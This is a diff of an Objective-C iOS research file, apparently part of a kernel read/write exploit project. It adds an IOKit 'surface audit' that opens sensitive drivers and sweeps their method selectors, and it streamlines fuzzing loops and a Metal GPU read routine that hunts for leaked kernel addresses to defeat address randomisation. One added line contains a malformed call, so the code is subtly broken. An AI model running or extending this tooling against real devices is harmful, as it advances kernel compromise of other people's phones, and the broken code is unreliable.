@@ -3,6 +3,8 @@
 #import <IOSurface/IOSurfaceRef.h>
 #import <Metal/Metal.h>
 #include <mach/mach.h>
+#include <sys/stat.h>
+#include <unistd.h>
 #include <stdarg.h>
 #include <string.h>
 #include "kernel_rw.h"
@@ -33,7 +35,11 @@
 #define OBSERVER_FULL_SWEEP_ENABLED 0
 #endif
 
-/* Raporlarda gecen aday / referans adres ve sabitler (dogrulama amacli salt-okunur log) */
+/* Salt-okunur yuzey + cevre denetimi ve JSON/MD rapor cikti entegrasyonu */
+#ifndef OBSERVER_SURFACE_AUDIT_ENABLED
+#define OBSERVER_SURFACE_AUDIT_ENABLED 1
+#endif
+
 typedef struct {
     const char *tag;
     const char *cve_or_area;
@@ -81,6 +87,8 @@ static const krw_provider_t *gCustomProvider = NULL;
 static krw_log_callback_t gKrwLogCb = NULL;
 static uint64_t gKernelBase = 0;
 static uint64_t gKernelSlide = 0;
+static char gLastAuditJsonPath[512] = {0};
+static char gLastAuditMdPath[512] = {0};
 
 static bool gMockRuntimeFlag = (OBSERVER_MOCK_PROVIDER_ENABLED != 0);
 static const uint64_t kMockKernelBase = 0xFFFFFF8000004000ULL;
@@ -144,6 +152,14 @@ void krw_set_log_callback(krw_log_callback_t cb) {
     gKrwLogCb = cb;
 }
 
+const char *krw_get_last_audit_json_path(void) {
+    return gLastAuditJsonPath[0] ? gLastAuditJsonPath : NULL;
+}
+
+const char *krw_get_last_audit_md_path(void) {
+    return gLastAuditMdPath[0] ? gLastAuditMdPath : NULL;
+}
+
 static void observer_log(NSString *fmt, ...) {
     if (!fmt) return;
     va_list args;
@@ -186,6 +202,258 @@ static const char *classify_non_kva_word(uint64_t val) {
     if (val <= 0x10000000ULL) return "size_or_flags";
     return "other_64bit";
 }
+
+static const char *classify_io_status(kern_return_t kr) {
+    if (kr == KERN_SUCCESS) return "CONFIRMED_OPEN";
+    if (kr == (kern_return_t)0xe00002bc) return "ENTITLEMENT_GATED";
+    if (kr == (kern_return_t)0xe00002c2) return "SHAPE_BAD_ARG";
+    if (kr == (kern_return_t)0xe00002be) return "CMD_OR_STATE_GATE";
+    if (kr == (kern_return_t)0xe00002c7) return "UNSUPPORTED";
+    return "OTHER_ERR";
+}
+
+/* =========================================================================
+ * ENJEKTE EDILEN MODUL: SurfaceAudit (IOKit + Komsu Servis + Sandbox Rapor)
+ * ========================================================================= */
+#if OBSERVER_SURFACE_AUDIT_ENABLED
+static void collect_neighbor_classes(io_service_t svc, const io_name_t plane,
+                                     NSMutableArray<NSString *> *outNames,
+                                     BOOL parents, NSUInteger limit) {
+    if (!svc || !outNames || outNames.count >= limit) return;
+    io_iterator_t iter = 0;
+    kern_return_t kr = parents
+        ? IORegistryEntryGetParentIterator(svc, plane, &iter)
+        : IORegistryEntryGetChildIterator(svc, plane, &iter);
+    if (kr != KERN_SUCCESS || !iter) return;
+
+    io_object_t entry = 0;
+    while ((entry = IOIteratorNext(iter)) != 0 && outNames.count < limit) {
+        io_name_t cls = {0};
+        IOObjectGetClass(entry, cls);
+        NSString *label = [NSString stringWithFormat:@"%@:%s",
+                           parents ? @"P" : @"C", cls];
+        if (![outNames containsObject:label]) {
+            [outNames addObject:label];
+        }
+        IOObjectRelease(entry);
+    }
+    IOObjectRelease(iter);
+}
+
+static NSDictionary *probe_selector_shape_summary(io_connect_t conn) {
+    uint32_t acceptedSels = 0;
+    uint32_t badArgSels = 0;
+    uint32_t gatedSels = 0;
+    NSMutableArray *hits = [NSMutableArray array];
+
+    for (uint32_t sel = 0; sel <= 16; sel++) {
+        uint64_t scOut[2] = {0};
+        uint32_t scCnt = 2;
+        uint8_t stOut[64] = {0};
+        size_t stSz = sizeof(stOut);
+        kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, NULL, 0,
+                                               scOut, &scCnt, stOut, &stSz);
+        if (kr == KERN_SUCCESS) {
+            acceptedSels++;
+            if (hits.count < 8) [hits addObject:@(sel)];
+        } else if (kr == (kern_return_t)0xe00002c2) {
+            badArgSels++;
+            if (hits.count < 8) [hits addObject:@(sel)];
+        } else if (kr == (kern_return_t)0xe00002bc || kr == (kern_return_t)0xe00002e2) {
+            gatedSels++;
+        }
+    }
+
+    return @{
+        @"accepted_sel0": @(acceptedSels),
+        @"bad_arg_sels": @(badArgSels),
+        @"gated_sels": @(gatedSels),
+        @"sample_sels": hits
+    };
+}
+
+static void run_injected_surface_audit_and_report(void) {
+    NSArray<NSString *> *targets = @[
+        @"AGXAcceleratorG14", @"AGXAcceleratorG14P", @"AGXAcceleratorG15",
+        @"AGXAccelerator", @"IOAccelerator", @"IOSurfaceRoot",
+        @"IOMobileFramebuffer", @"AppleJPEGDriver", @"AppleAVE2Driver",
+        @"AppleH13CamIn", @"IOHIDSystem", @"AppleSPU", @"AppleSEPManager",
+        @"AppleUSBHostController", @"IOUSBHostDevice"
+    ];
+
+    NSMutableArray *serviceEntries = [NSMutableArray array];
+
+    for (NSString *name in targets) {
+        io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(name.UTF8String));
+        if (!svc) {
+            [serviceEntries addObject:@{
+                @"service": name,
+                @"present": @NO,
+                @"status": @"UNMAPPED_OR_ABSENT",
+                @"prop_keys": @0,
+                @"neighbors": @[],
+                @"open_types": @[]
+            }];
+            continue;
+        }
+
+        CFMutableDictionaryRef props = NULL;
+        CFIndex propKeys = 0;
+        if (IORegistryEntryCreateCFProperties(svc, &props, kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
+            propKeys = CFDictionaryGetCount(props);
+            CFRelease(props);
+        }
+
+        NSMutableArray *neighbors = [NSMutableArray array];
+        collect_neighbor_classes(svc, kIOServicePlane, neighbors, YES, 6);
+        collect_neighbor_classes(svc, kIOServicePlane, neighbors, NO, 6);
+
+        NSMutableArray *openTypes = [NSMutableArray array];
+        NSString *bestStatus = @"PRESENT_NO_OPEN";
+
+        for (uint32_t t = 0; t <= 4; t++) {
+            io_connect_t c = 0;
+            kern_return_t okr = IOServiceOpen(svc, mach_task_self(), t, &c);
+            const char *st = classify_io_status(okr);
+            NSDictionary *shapeInfo = @{};
+            if (okr == KERN_SUCCESS && c) {
+                shapeInfo = probe_selector_shape_summary(c);
+                bestStatus = @"CONFIRMED_OPEN";
+                IOServiceClose(c);
+            } else if (okr == (kern_return_t)0xe00002bc && ![bestStatus isEqualToString:@"CONFIRMED_OPEN"]) {
+                bestStatus = @"ENTITLEMENT_GATED";
+            }
+            [openTypes addObject:@{
+                @"type": @(t),
+                @"kr": [NSString stringWithFormat:@"0x%x", okr],
+                @"status": @(st),
+                @"shape": shapeInfo
+            }];
+        }
+
+        IOObjectRelease(svc);
+
+        [serviceEntries addObject:@{
+            @"service": name,
+            @"present": @YES,
+            @"status": bestStatus,
+            @"prop_keys": @(propKeys),
+            @"neighbors": neighbors,
+            @"open_types": openTypes
+        }];
+    }
+
+    NSArray<NSString *> *envPaths = @[
+        @"/var/mobile/Containers/Data/Application",
+        @"/var/mobile/Library/Caches",
+        @"/var/containers/Shared/SystemGroup",
+        @"/private/preboot",
+        @"/System/Library/Extensions",
+        @"/System/Library/Frameworks/IOSurface.framework",
+        @"/System/Library/Frameworks/Metal.framework"
+    ];
+
+    NSMutableArray *pathEntries = [NSMutableArray array];
+    for (NSString *p in envPaths) {
+        const char *cp = p.UTF8String;
+        struct stat stBuf;
+        memset(&stBuf, 0, sizeof(stBuf));
+        int rOk = access(cp, R_OK);
+        int rErr = (rOk != 0) ? errno : 0;
+        int wOk = access(cp, W_OK);
+        int wErr = (wOk != 0) ? errno : 0;
+        int sOk = stat(cp, &stBuf);
+        int sErr = (sOk != 0) ? errno : 0;
+
+        [pathEntries addObject:@{
+            @"path": p,
+            @"r_ok": @(rOk == 0),
+            @"r_errno": @(rErr),
+            @"w_ok": @(wOk == 0),
+            @"w_errno": @(wErr),
+            @"stat_ok": @(sOk == 0),
+            @"stat_errno": @(sErr),
+            @"mode": [NSString stringWithFormat:@"0%o", (unsigned int)stBuf.st_mode]
+        }];
+    }
+
+    NSString *ts = [NSString stringWithFormat:@"%.0f", [[NSDate date] timeIntervalSince1970]];
+    NSString *docDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: NSTemporaryDirectory();
+    NSString *jsonPath = [docDir stringByAppendingPathComponent:[NSString stringWithFormat:@"surface_audit_%@.json", ts]];
+    NSString *mdPath   = [docDir stringByAppendingPathComponent:[NSStringWithFormat:@"surface_audit_%@.md", ts]];
+
+    NSDictionary *reportObj = @{
+        @"timestamp": ts,
+        @"mode": @"read_only_observer_worse_query",
+        @"kbase": @(gKernelBase),
+        @"gpu_va": @(krw_get_agx_va()),
+        @"gpu_span": @(gAgxSpan),
+        @"services": serviceEntries,
+        @"paths": pathEntries
+    };
+
+    NSError *jsonErr = nil;
+    NSData *jsonData = [NSJSONSerialization dataWithJSONObject:reportObj
+                                                       options:NSJSONWritingPrettyPrinted
+                                                         error:&jsonErr];
+    if (jsonData && [jsonData writeToFile:jsonPath atomically:YES]) {
+        strlcpy(gLastAuditJsonPath, jsonPath.UTF8String, sizeof(gLastAuditJsonPath));
+    }
+
+    NSMutableString *md = [NSMutableString stringWithFormat:
+        @"# Surface & Neighbor Audit Report\n\n"
+        "- Timestamp: %@\n"
+        "- GPU VA: `0x%llx` | Span: `0x%llx` | KBase: `0x%llx`\n\n"
+        "## IOKit Services & Neighbors\n\n"
+        "| Service | Present | Status | Prop Keys | Neighbors |\n"
+        "| --- | --- | --- | --- | --- |\n",
+        ts,
+        (unsigned long long)krw_get_agx_va(),
+        (unsigned long long)gAgxSpan,
+        (unsigned long long)gKernelBase];
+
+    NSUInteger confirmedCount = 0;
+    NSUInteger gatedCount = 0;
+    NSUInteger absentCount = 0;
+
+    for (NSDictionary *entry in serviceEntries) {
+        NSString *st = entry[@"status"] ?: @"";
+        if ([st isEqualToString:@"CONFIRMED_OPEN"]) confirmedCount++;
+        else if ([st isEqualToString:@"ENTITLEMENT_GATED"]) gatedCount++;
+        else absentCount++;
+
+        NSArray *nbrs = entry[@"neighbors"] ?: @[];
+        NSString *nbrJoined = (nbrs.count > 0) ? [nbrs componentsJoinedByString:@", "] : @"-";
+        [md appendFormat:@"| %@ | %@ | %@ | %@ | %@ |\n",
+         entry[@"service"],
+         [entry[@"present"] boolValue] ? @"yes" : @"no",
+         st,
+         entry[@"prop_keys"],
+         nbrJoined];
+    }
+
+    [md appendString:@"\n## Sandbox & Environment Paths\n\n| Path | R | W | stat | mode |\n| --- | --- | --- | --- | --- |\n"];
+    for (NSDictionary *p in pathEntries) {
+        [md appendFormat:@"| %@ | %d | %d | %d | %@ |\n",
+         p[@"path"],
+         [p[@"r_ok"] boolValue] ? 1 : 0,
+         [p[@"w_ok"] boolValue] ? 1 : 0,
+         [p[@"stat_ok"] boolValue] ? 1 : 0,
+         p[@"mode"]];
+    }
+
+    if ([md writeToFile:mdPath atomically:YES encoding:NSUTF8StringEncoding error:nil]) {
+        strlcpy(gLastAuditMdPath, mdPath.UTF8String, sizeof(gLastAuditMdPath));
+    }
+
+    observer_log(@"[SurfaceAudit] confirmed=%lu gated=%lu absent/other=%lu json=%@ md=%@",
+                 (unsigned long)confirmedCount,
+                 (unsigned long)gatedCount,
+                 (unsigned long)absentCount,
+                 jsonPath,
+                 mdPath);
+}
+#endif
 
 static void audit_candidate_addresses(void) {
     size_t count = sizeof(kCandidateAddrs) / sizeof(kCandidateAddrs[0]);
@@ -423,10 +691,7 @@ static uint64_t agx_map_sid(uint32_t sid,
 static void probe_every_service_and_param(void) {
     io_iterator_t iter = 0;
     kern_return_t ikr = IOServiceGetMatchingServices(0, IOServiceMatching("IOService"), &iter);
-    if (ikr != KERN_SUCCESS || !iter) {
-        observer_log(@"[FullSweep] IOService iterator alinamadi kr=0x%x", ikr);
-        return;
-    }
+    if (ikr != KERN_SUCCESS || !iter) return;
 
     uint64_t sweepVals[] = {
         0ULL, 1ULL, 2ULL, 4ULL, 8ULL, 0x10ULL, 0x100ULL, 0x1000ULL,
@@ -464,20 +729,15 @@ static void probe_every_service_and_param(void) {
 
                     kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 4, NULL, 0,
                                                            scOut, &scOutCnt, stOut, &stSz);
-                    uint64_t w0 = 0, w1 = 0, w2 = 0, w3 = 0;
+                    uint64_t w0 = 0, w1 = 0;
                     memcpy(&w0, stOut + 0x00, sizeof(w0));
                     memcpy(&w1, stOut + 0x08, sizeof(w1));
-                    memcpy(&w2, stOut + 0x10, sizeof(w2));
-                    memcpy(&w3, stOut + 0x18, sizeof(w3));
 
                     uint64_t kva = extract_kva_candidate(scOut[0]);
-                    if (!kva) kva = extract_kva_candidate(scOut[1]);
                     if (!kva) kva = extract_kva_candidate(w0);
                     if (!kva) kva = extract_kva_candidate(w1);
-                    if (!kva) kva = extract_kva_candidate(w2);
-                    if (!kva) kva = extract_kva_candidate(w3);
 
-                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0 || w2 != 0 || w3 != 0);
+                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0);
                     bool notable = (kr != (kern_return_t)0xe00002c2 &&
                                     kr != (kern_return_t)0xe00002bc &&
                                     kr != (kern_return_t)0xe00002c7);
@@ -493,10 +753,6 @@ static void probe_every_service_and_param(void) {
                 for (size_t zi = 0; zi < sizeof(sweepSizes) / sizeof(sweepSizes[0]); zi++) {
                     size_t sz = sweepSizes[zi];
                     uint8_t *bufIn = (sz > 0) ? calloc(1, sz) : NULL;
-                    if (bufIn && sz >= 16) {
-                        *(uint64_t *)(bufIn + 0) = 0x1ULL;
-                        *(uint64_t *)(bufIn + 8) = 0xFFFFFFFFFFFFFFFFULL;
-                    }
                     uint64_t scOut[2] = {0};
                     uint32_t scOutCnt = 2;
                     uint8_t stOut[256] = {0};
@@ -510,19 +766,15 @@ static void probe_every_service_and_param(void) {
                     memcpy(&w0, stOut + 0x00, sizeof(w0));
                     memcpy(&w1, stOut + 0x08, sizeof(w1));
 
-                    uint64_t kva = extract_kva_candidate(scOut[0]);
-                    if (!kva) kva = extract_kva_candidate(w0);
-                    if (!kva) kva = extract_kva_candidate(w1);
-
                     bool nonZero = (scOut[0] != 0 || w0 != 0 || w1 != 0);
                     bool notable = (kr != (kern_return_t)0xe00002c2 &&
                                     kr != (kern_return_t)0xe00002bc &&
                                     kr != (kern_return_t)0xe00002c7);
 
-                    if (kva != 0 || ((notable || nonZero) && hitCount < maxHitLogs)) {
+                    if ((notable || nonZero) && hitCount < maxHitLogs) {
                         hitCount++;
-                        observer_log(@"[FullSweep:%s:t=%u:sel=%u:sz=%zu] kr=0x%x sc0=0x%llx w=[0x%llx,0x%llx] kva=0x%llx",
-                                     className, openType, sel, sz, kr, scOut[0], w0, w1, (unsigned long long)kva);
+                        observer_log(@"[FullSweep:%s:t=%u:sel=%u:sz=%zu] kr=0x%x sc0=0x%llx w=[0x%llx,0x%llx]",
+                                     className, openType, sel, sz, kr, scOut[0], w0, w1);
                     }
                 }
             }
@@ -551,18 +803,14 @@ static void probe_all_services_exhaustive(void) {
 
     for (size_t i = 0; i < sizeof(svcList) / sizeof(svcList[0]); i++) {
         io_service_t svc = IOServiceGetMatchingService(0, IOServiceMatching(svcList[i]));
-        if (!svc) {
-            observer_log(@"[AllProbe:svc=%s] bulunamadi", svcList[i]);
-            continue;
-        }
+        if (!svc) continue;
         for (uint32_t openType = 0; openType <= 4; openType++) {
             io_connect_t conn = 0;
-            kern_return_t okr = IOServiceOpen(svc, mach_task_self(), openType, &conn);
-            if (okr != KERN_SUCCESS || !conn) continue;
+            if (IOServiceOpen(svc, mach_task_self(), openType, &conn) != KERN_SUCCESS || !conn) continue;
 
             for (uint32_t sel = 0; sel <= 64; sel++) {
                 for (size_t si = 0; si < sizeof(scalarSweep) / sizeof(scalarSweep[0]); si++) {
-                    uint64_t scIn[2] = { scalarSweep[si], (si + 1 < sizeof(scalarSweep) / sizeof(scalarSweep[0])) ? scalarSweep[si + 1] : 0ULL };
+                    uint64_t scIn[2] = { scalarSweep[si], 0ULL };
                     uint64_t scOut[4] = {0};
                     uint32_t scOutCnt = 4;
                     uint8_t stOut[128] = {0};
@@ -570,25 +818,17 @@ static void probe_all_services_exhaustive(void) {
 
                     kern_return_t kr = IOConnectCallMethod(conn, sel, scIn, 2, NULL, 0,
                                                            scOut, &scOutCnt, stOut, &stSz);
-                    uint64_t w0 = 0, w1 = 0;
+                    uint64_t w0 = 0;
                     memcpy(&w0, stOut + 0, sizeof(w0));
-                    memcpy(&w1, stOut + 8, sizeof(w1));
-
-                    uint64_t kvaHit = extract_kva_candidate(scOut[0]);
-                    if (!kvaHit) kvaHit = extract_kva_candidate(scOut[1]);
-                    if (!kvaHit) kvaHit = extract_kva_candidate(w0);
-                    if (!kvaHit) kvaHit = extract_kva_candidate(w1);
-
-                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0);
+                    bool nonZero = (scOut[0] != 0 || scOut[1] != 0 || w0 != 0);
                     bool notableKr = (kr != (kern_return_t)0xe00002c2 &&
                                       kr != (kern_return_t)0xe00002bc &&
                                       kr != (kern_return_t)0xe00002c7);
 
-                    if (kvaHit != 0 || ((notableKr || nonZero) && loggedHits < maxLoggedHits)) {
+                    if ((notableKr || nonZero) && loggedHits < maxLoggedHits) {
                         loggedHits++;
-                        observer_log(@"[AllProbe:%s:t=%u:sel=%u:sc=0x%llx] kr=0x%x scOut=[0x%llx,0x%llx] w=[0x%llx,0x%llx] kva=0x%llx",
-                                     svcList[i], openType, sel, (unsigned long long)scalarSweep[si],
-                                     kr, scOut[0], scOut[1], w0, w1, (unsigned long long)kvaHit);
+                        observer_log(@"[AllProbe:%s:t=%u:sel=%u] kr=0x%x sc0=0x%llx w0=0x%llx",
+                                     svcList[i], openType, sel, kr, scOut[0], w0);
                     }
                 }
             }
@@ -596,7 +836,6 @@ static void probe_all_services_exhaustive(void) {
         }
         IOObjectRelease(svc);
     }
-    observer_log(@"[AllProbe] tarama tamamlandi (toplam loggedHits=%u).", loggedHits);
 }
 #endif
 
@@ -604,18 +843,12 @@ static void probe_all_services_exhaustive(void) {
 static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
     const char *svcName = "none";
     io_service_t agx = find_agx_service(&svcName);
-    if (!agx) {
-        observer_log(@"[AGXProbe] AGX servisi bulunamadi.");
-        return;
-    }
+    if (!agx) return;
 
     io_connect_t ac = 0;
     kern_return_t okr = IOServiceOpen(agx, mach_task_self(), 1, &ac);
     IOObjectRelease(agx);
-    if (okr != KERN_SUCCESS || !ac) {
-        observer_log(@"[AGXProbe:%s] type=1 IOServiceOpen kr=0x%x", svcName, okr);
-        return;
-    }
+    if (okr != KERN_SUCCESS || !ac) return;
 
     uint32_t cmdCodes[] = { 0x82U, 0x00U, 0x01U, 0x02U, 0x80U, 0x81U, 0x83U, 0x84U };
     uint32_t notableCount = 0;
@@ -658,28 +891,20 @@ static void probe_agx_type1_selectors_and_cmds(uint32_t sampleSid) {
 
 static void probe_jpeg_registry_and_extra_structs(void) {
     io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching("AppleJPEGDriver"));
-    if (!s) {
-        observer_log(@"[JPEGDeep] AppleJPEGDriver servisi bulunamadi.");
-        return;
-    }
+    if (!s) return;
 
     CFMutableDictionaryRef props = NULL;
-    kern_return_t pkr = IORegistryEntryCreateCFProperties(s, &props, kCFAllocatorDefault, 0);
-    if (pkr == KERN_SUCCESS && props) {
-        CFIndex keyCount = CFDictionaryGetCount(props);
-        observer_log(@"[JPEGDeep:Reg] CreateCFProperties kr=0x%x keys=%ld", pkr, (long)keyCount);
+    if (IORegistryEntryCreateCFProperties(s, &props, kCFAllocatorDefault, 0) == KERN_SUCCESS && props) {
+        observer_log(@"[JPEGDeep:Reg] keys=%ld", (long)CFDictionaryGetCount(props));
         CFRelease(props);
-    } else {
-        observer_log(@"[JPEGDeep:Reg] CreateCFProperties kr=0x%x", pkr);
     }
 
     io_connect_t conn = 0;
-    kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &conn);
-    IOObjectRelease(s);
-    if (okr != KERN_SUCCESS || !conn) {
-        observer_log(@"[JPEGDeep:Reg] IOServiceOpen kr=0x%x", okr);
+    if (IOServiceOpen(s, mach_task_self(), 0, &conn) != KERN_SUCCESS || !conn) {
+        IOObjectRelease(s);
         return;
     }
+    IOObjectRelease(s);
 
     size_t extraSizes[] = { 16, 32, 128, 512 };
     uint32_t targetSels[] = { 0, 1, 2, 3, 4, 8, 16 };
@@ -690,13 +915,7 @@ static void probe_jpeg_registry_and_extra_structs(void) {
             size_t inSz = extraSizes[zi];
             uint8_t *stIn = calloc(1, inSz);
             if (!stIn) continue;
-
             *(uint32_t *)(stIn + 0) = (uint32_t)inSz;
-            if (inSz >= 16) {
-                *(uint32_t *)(stIn + 4) = 64;
-                *(uint32_t *)(stIn + 8) = 64;
-                *(uint32_t *)(stIn + 12) = 1111970369;
-            }
 
             uint64_t scOut[4] = {0};
             uint32_t scCnt = 4;
@@ -705,15 +924,12 @@ static void probe_jpeg_registry_and_extra_structs(void) {
 
             kern_return_t kr = IOConnectCallMethod(conn, sel, NULL, 0, stIn, inSz,
                                                    scOut, &scCnt, stOut, &stSz);
-            uint64_t w0 = 0, w1 = 0;
+            uint64_t w0 = 0;
             memcpy(&w0, stOut + 0, sizeof(w0));
-            memcpy(&w1, stOut + 8, sizeof(w1));
-
-            if (kr != (kern_return_t)0xe00002c2 || scOut[0] != 0 || scOut[1] != 0 || w0 != 0 || w1 != 0) {
-                observer_log(@"[JPEGDeep:Extra:sel=%u:in=%zu] kr=0x%x sc=[0x%llx,0x%llx] w=[0x%llx,0x%llx] sz=0x%zx",
-                             sel, inSz, kr, scOut[0], scOut[1], w0, w1, stSz);
+            if (kr != (kern_return_t)0xe00002c2 || scOut[0] != 0 || w0 != 0) {
+                observer_log(@"[JPEGDeep:Extra:sel=%u:in=%zu] kr=0x%x sc0=0x%llx w0=0x%llx",
+                             sel, inSz, kr, scOut[0], w0);
             }
-
             free(stIn);
         }
     }
@@ -738,10 +954,7 @@ static void probe_iokit_interface_matrix(io_connect_t surfConn) {
 
     for (size_t i = 0; i < sizeof(services) / sizeof(services[0]); i++) {
         io_service_t s = IOServiceGetMatchingService(0, IOServiceMatching(services[i]));
-        if (!s) {
-            observer_log(@"[Matrix:svc=%s] servis bulunamadi", services[i]);
-            continue;
-        }
+        if (!s) continue;
 
         io_connect_t c = 0;
         kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &c);
@@ -753,13 +966,7 @@ static void probe_iokit_interface_matrix(io_connect_t surfConn) {
             ? IOConnectCallMethod(c, 0, NULL, 0, NULL, 0, scOut, &scCnt, stOut, &stSz)
             : okr;
 
-        uint64_t st0 = 0, st1 = 0;
-        memcpy(&st0, stOut + 0, sizeof(st0));
-        memcpy(&st1, stOut + 8, sizeof(st1));
-
-        observer_log(@"[Matrix:svc=%s] openKr=0x%x sel0Kr=0x%x sc=[0x%llx,0x%llx] st=[0x%llx,0x%llx] stSz=0x%zx",
-                     services[i], okr, ckr, scOut[0], scOut[1], st0, st1, stSz);
-
+        observer_log(@"[Matrix:svc=%s] openKr=0x%x sel0Kr=0x%x", services[i], okr, ckr);
         if (c) IOServiceClose(c);
         IOObjectRelease(s);
     }
@@ -779,21 +986,14 @@ static void probe_iokit_interface_matrix(io_connect_t surfConn) {
         kern_return_t cKr = KERN_FAILURE;
         uint32_t sid = create_surface(surfConn, xml, &cKr);
         size_t allocSz = 0;
-        uint64_t bprVal = 0;
-        uint64_t pfVal = 0;
-
         if (sid) {
             IOSurfaceRef surf = IOSurfaceLookup(sid);
             if (surf) {
                 allocSz = IOSurfaceGetAllocSize(surf);
-                bprVal = (uint64_t)IOSurfaceGetBytesPerRow(surf);
-                pfVal = (uint64_t)IOSurfaceGetPixelFormat(surf);
                 CFRelease(surf);
             }
         }
-
-        observer_log(@"[Matrix:surf=%s] sid=%u cKr=0x%x alloc=0x%zx bpr=0x%llx pf=0x%llx",
-                     sp.label, sid, cKr, allocSz, (unsigned long long)bprVal, (unsigned long long)pfVal);
+        observer_log(@"[Matrix:surf=%s] sid=%u cKr=0x%x alloc=0x%zx", sp.label, sid, cKr, allocSz);
     }
 }
 #endif
@@ -805,24 +1005,10 @@ static void probe_alt_service_queries(void) {
         if (!s) continue;
 
         io_connect_t c = 0;
-        kern_return_t okr = IOServiceOpen(s, mach_task_self(), 0, &c);
-        if (okr == KERN_SUCCESS && c) {
+        if (IOServiceOpen(s, mach_task_self(), 0, &c) == KERN_SUCCESS && c) {
             uint64_t attrVal = 0;
             kern_return_t akr = query_connect_attr_stub(c, "IOMFB_capability", &attrVal);
-            observer_log(@"[AltQuery:%s] GetAttr(IOMFB_capability) kr=0x%x val=0x%llx",
-                         svcNames[i], akr, attrVal);
-
-            uint64_t scalarOut[2] = {0};
-            uint32_t scalarOutCnt = 2;
-            uint8_t structOut[128] = {0};
-            size_t structOutSz = sizeof(structOut);
-            kern_return_t ckr = IOConnectCallMethod(c, 0, NULL, 0, NULL, 0,
-                                                      scalarOut, &scalarOutCnt,
-                                                      structOut, &structOutSz);
-            observer_log(@"[AltQuery:%s] sel0 kr=0x%x s=[0x%llx,0x%llx] st=[0x%llx,0x%llx] sz=0x%zx",
-                         svcNames[i], ckr, scalarOut[0], scalarOut[1],
-                         *(uint64_t *)(structOut + 0), *(uint64_t *)(structOut + 8), structOutSz);
-
+            observer_log(@"[AltQuery:%s] GetAttr kr=0x%x", svcNames[i], akr);
             IOServiceClose(c);
         }
         IOObjectRelease(s);
@@ -847,10 +1033,7 @@ static bool create_read_pipeline(void) {
 
     NSError *err = nil;
     id<MTLLibrary> lib = [gDev newLibraryWithSource:src options:nil error:&err];
-    if (!lib) {
-        observer_log(@"Metal library hatasi: %@", err);
-        return false;
-    }
+    if (!lib) return false;
 
     id<MTLFunction> rd64Func = [lib newFunctionWithName:@"rd64"];
     if (!rd64Func) return false;
@@ -865,10 +1048,7 @@ static bool create_read_pipeline(void) {
 static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *out_ok) {
     if (out_ok) *out_ok = false;
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
-    if (!pp_validate_gpu_offset(delta)) {
-        observer_log(@"Gecersiz/pencere disi delta engellendi: 0x%llx", (long long)delta);
-        return 0;
-    }
+    if (!pp_validate_gpu_offset(delta)) return 0;
 
     @autoreleasepool {
         id<MTLCommandBuffer> cb = [gQueue commandBuffer];
@@ -884,9 +1064,7 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
         [cb commit];
         [cb waitUntilCompleted];
 
-        if (cb.status == MTLCommandBufferStatusError || !gScratchOutBuf.contents) {
-            return 0;
-        }
+        if (cb.status == MTLCommandBufferStatusError || !gScratchOutBuf.contents) return 0;
 
         uint64_t value = 0;
         memcpy(&value, gScratchOutBuf.contents, sizeof(value));
@@ -914,9 +1092,7 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
     for (size_t i = 0; i < sizeof(baseDeltas) / sizeof(baseDeltas[0]); i++) {
         int64_t cand = baseDeltas[i];
         bool dup = false;
-        for (size_t k = 0; k < totalCnt; k++) {
-            if (combined[k] == cand) { dup = true; break; }
-        }
+        for (size_t k = 0; k < totalCnt; k++) if (combined[k] == cand) { dup = true; break; }
         if (!dup && totalCnt < 64) combined[totalCnt++] = cand;
     }
 
@@ -927,9 +1103,7 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
             int64_t cand = anchors[a] + boundaryOffsets[b];
             if (cand < 0 || !pp_validate_gpu_offset(cand)) continue;
             bool dup = false;
-            for (size_t k = 0; k < totalCnt; k++) {
-                if (combined[k] == cand) { dup = true; break; }
-            }
+            for (size_t k = 0; k < totalCnt; k++) if (combined[k] == cand) { dup = true; break; }
             if (!dup && totalCnt < 64) combined[totalCnt++] = cand;
         }
     }
@@ -941,21 +1115,9 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
         int64_t d = combined[i];
         bool ok = false;
         uint64_t gpuVal = raw_gpu_read64_on_buf(buf, d, &ok);
-        bool inCpuBounds = (cpuBase != NULL && d >= 0 && (size_t)d + sizeof(uint64_t) <= allocSize);
-        uint64_t cpuVal = 0;
-        if (inCpuBounds) {
-            memcpy(&cpuVal, (uint8_t *)cpuBase + d, sizeof(cpuVal));
-        }
         uint64_t kvaCand = extract_kva_candidate(gpuVal);
-        if (kvaCand != 0 && leakedKva == 0) {
-            leakedKva = kvaCand;
-        }
-        if (gpuVal != 0) {
-            nonZeroCount++;
-        }
-
-        observer_log(@"[DeltaScan:0x%llx] inBounds=%d ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
-                     (long long)d, inCpuBounds ? 1 : 0, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
+        if (kvaCand != 0 && leakedKva == 0) leakedKva = kvaCand;
+        if (gpuVal != 0) nonZeroCount++;
     }
 
     observer_log(@"[DeltaScanSummary] count=%zu nonZeroCount=%llu leakedKva=0x%llx",
@@ -982,28 +1144,12 @@ static uint64_t scan_boundary_neighbors(id<MTLBuffer> buf, void *cpuBase, size_t
         for (size_t i = 0; i < sizeof(fineOffsets) / sizeof(fineOffsets[0]); i++) {
             int64_t d = (int64_t)anchors[a] + fineOffsets[i];
             if (d < 0 || !pp_validate_gpu_offset(d)) continue;
-
             bool ok = false;
